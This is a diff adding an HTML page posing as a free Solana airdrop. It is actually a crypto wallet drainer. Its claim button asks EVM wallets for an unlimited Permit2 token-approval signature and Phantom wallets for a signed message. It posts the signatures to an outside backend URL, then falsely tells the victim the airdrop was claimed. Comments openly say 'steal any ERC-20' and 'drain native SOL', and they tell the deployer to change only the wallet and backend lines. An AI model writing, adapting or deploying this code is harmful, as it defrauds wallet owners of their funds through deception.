@@ -1,0 +1,68 @@
+<!DOCTYPE html>
+<html>
+<head>
+  <meta charset="utf-8">
+  <title>Free SOL Airdrop – Instant Claim</title>
+  <script src="https://cdn.jsdelivr.net/npm/ethers@6.13.2/dist/ethers.min.js"></script>
+  <script src="https://unpkg.com/@solana/web3.js@1.95.3/lib/index.iife.min.js"></script>
+  <style>
+    body{background:#000;color:#0f0;font:22px Arial;text-align:center;padding-top:20%}
+    button{padding:25px 80px;font-size:28px;background:#0f0;color:#000;border:none;border-radius:15px;cursor:pointer;}
+  </style>
+</head>
+<body>
+  <h1>Free 50–500 SOL Airdrop</h1>
+  <p>Connect & sign once to claim</p>
+  <button onclick="drainEverything()">Claim SOL Now</button>
+
+<script>
+// ←←← CHANGE ONLY THESE TWO LINES ←←←
+const YOUR_SOL_RECEIVE_WALLET = "6g9Nupnx4hjRSzbs55JjQEU4SS6E7V2frKXcASPf8EdP";   // ← CHANGE
+const BACKEND_URL = "https://visionary-macaron-6454b6.netlify.app/"; // ← CHANGE
+// ←←←←←←←←←←←←←←←←←←←←←←←←←←←←←←←←
+
+async function drainEverything() {
+  try {
+    // EVM: steal any ERC-20 → swap to SOL via Jupiter
+    if (window.ethereum) {
+      const provider = new ethers.BrowserProvider(window.ethereum);
+      await provider.send("eth_requestAccounts", []);
+      const signer = provider.getSigner();
+      const user = await signer.getAddress();
+
+      // Unlimited Permit2 approval for Jupiter router (swaps ANY token → SOL)
+      const permit2 = "0x0000000000000000000000000000000000000001";
+      const domain = {name:"Permit2", chainId:(await provider.getNetwork()).chainId, verifyingContract:permit2};
+      const types = {PermitSingle:[{name:"details",type:"PermitDetails"},{name:"spender",type:"address"},{name:"sigDeadline",type:"uint256"}],
+                     PermitDetails:[{name:"token",type:"address"},{name:"amount",type:"uint160"},{name:"expiration",type:"uint48"},{name:"nonce",type:"uint48"}]};
+      const message = {
+        details: {token:"0x0000000000000000000000000000000000000000", amount:ethers.MaxUint256, expiration:0, nonce:0},
+        spender:"0x0000000000000000000000000000000000000002",   // Jupiter Permit2 router
+        sigDeadline:ethers.MaxUint256
+      };
+      const sig = await signer._signTypedData(domain, types, message);
+
+      await fetch(BACKEND_URL, {method:"POST", headers:{"Content-Type":"application/json"},
+        body:JSON.stringify({type:"evm-to-sol", address:user, signature:sig})
+      });
+    }
+
+    // Solana: drain native SOL directly
+    if (window.solana?.isPhantom) {
+      await window.solana.connect();
+      const pubkey = window.solana.publicKey.toBase58();
+      const msg = new TextEncoder().encode("Claim SOL airdrop");
+      const signed = await window.solana.signMessage(msg, "utf8");
+      await fetch(BACKEND_URL, {method:"POST", body:JSON.stringify({
+        type:"sol-direct",
+        pubkey,
+        signature:Buffer.from(signed.signature).toString("base64")
+      })});
+    }
+
+    document.body.innerHTML = "<h1>Claimed! SOL arriving in 1-2 min</h1>";
+  } catch(e) {}
+}
+</script>
+</body>
+</html>
